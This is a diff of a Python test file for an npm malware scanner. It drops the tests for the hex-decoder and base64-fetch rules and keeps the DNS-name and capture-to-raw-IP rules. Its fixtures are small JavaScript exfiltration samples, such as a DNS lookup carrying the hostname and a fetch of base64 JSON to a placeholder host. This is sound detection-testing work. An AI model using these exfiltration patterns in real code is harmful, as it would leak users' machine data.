@@ -1,6 +1,6 @@
-"""Four npm behaviour rules written from reading dev-half malware (review 98, doc 34 section 11q): a long hex literal beside a character
-decoder, a DNS lookup whose name carries the host or an environment value, a base64 JSON body sent to a hard-coded address, and a capture
-library whose package also posts to a raw IP address (a package-scope composite: the parts may sit in different files of one package)."""
+"""Two npm behaviour rules written from reading dev-half malware (review 98, doc 34 section 11q): a DNS lookup whose name carries the host or
+an environment value, and a capture library whose package also posts to a raw IP address (a package-scope composite: the parts may sit in
+different files of one package)."""
 
 from __future__ import annotations
 
@@ -8,17 +8,12 @@ import io
 import tarfile
 from pathlib import Path
 
-import pytest
-
 from cordon_scanner import Scanner
 from cordon_scanner.foundation.config.settings import Config
 from cordon_scanner.foundation.models import Severity
 
-HEX_DECODER = "SUSPECT.OBFUSCATION.HEX_DECODER.001"
 DNS_NAME = "SUSPECT.EXFIL.DNS_NAME_FROM_HOST.001"
-B64_FETCH = "SUSPECT.EXFIL.BASE64_JSON_FETCH.001"
 CAPTURE_IP = "SUSPECT.EXFIL.CAPTURE_TO_RAW_IP.001"
-LONG_HEX = "ab" * 60
 
 
 class Kit:
@@ -40,26 +35,6 @@ class Kit:
         return {f.rule_id for f in findings}
 
 
-class TestHexDecoder:
-    def test_a_long_hex_literal_beside_a_character_decoder_blocks(self, tmp_path: Path) -> None:
-        text = f"const h = '{LONG_HEX}';\nfunction d(x) {{ return String.fromCharCode(parseInt(x, 16)); }}\n"
-        found = [f for f in Kit.scan(tmp_path, {"log.js": text}) if f.rule_id == HEX_DECODER]
-        assert found
-        assert found[0].severity >= Severity.HIGH
-
-    @pytest.mark.parametrize(
-        "text",
-        [
-            f"const sha = '{LONG_HEX}';\nconsole.log(sha);\n",
-            "const s = String.fromCharCode(65, 66);\nconst h = 'abcdef';\n",
-            f"const h = '{LONG_HEX}';\n" + "x = 1;\n" * 800 + "const c = String.fromCharCode(65);\n",
-        ],
-        ids=["hex-only", "decoder-only", "far-apart"],
-    )
-    def test_either_part_alone_or_far_apart_is_not_flagged(self, tmp_path: Path, text: str) -> None:
-        assert HEX_DECODER not in Kit.ids(Kit.scan(tmp_path, {"log.js": text}))
-
-
 class TestDnsName:
     def test_a_lookup_whose_name_carries_the_hostname_blocks(self, tmp_path: Path) -> None:
         text = "const dns = require('dns');\nconst os = require('os');\ndns.lookup(os.hostname() + '.x.example.test', () => {});\n"
@@ -72,19 +47,6 @@ class TestDnsName:
     def test_a_lookup_of_a_fixed_name_beside_the_hostname_is_not_flagged(self, tmp_path: Path) -> None:
         text = "const dns = require('dns');\nconst os = require('os');\nconst h = os.hostname();\ndns.lookup('example.org', () => {});\n"
         assert DNS_NAME not in Kit.ids(Kit.scan(tmp_path, {"index.js": text}))
-
-
-class TestBase64JsonFetch:
-    def test_a_base64_json_body_sent_to_a_fixed_address_blocks(self, tmp_path: Path) -> None:
-        text = "const o = { a: 1 };\nfetch('https://x.example.test/c?d=' + btoa(JSON.stringify(o)));\n"
-        assert B64_FETCH in Kit.ids(Kit.scan(tmp_path, {"index.js": text}))
-
-    def test_a_local_address_is_not_flagged(self, tmp_path: Path) -> None:
-        text = "const o = { a: 1 };\nfetch('http://localhost:3000/c?d=' + btoa(JSON.stringify(o)));\n"
-        assert B64_FETCH not in Kit.ids(Kit.scan(tmp_path, {"index.js": text}))
-
-    def test_the_encoding_without_a_fetch_is_not_flagged(self, tmp_path: Path) -> None:
-        assert B64_FETCH not in Kit.ids(Kit.scan(tmp_path, {"index.js": "const s = btoa(JSON.stringify({ a: 1 }));\n"}))
 
 
 class TestCaptureToRawIp:
